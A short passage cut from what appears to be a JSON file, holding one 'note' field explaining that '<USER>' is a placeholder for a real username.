     "note": "<USER> is a placeholder - substitute the real username."
    },
    {
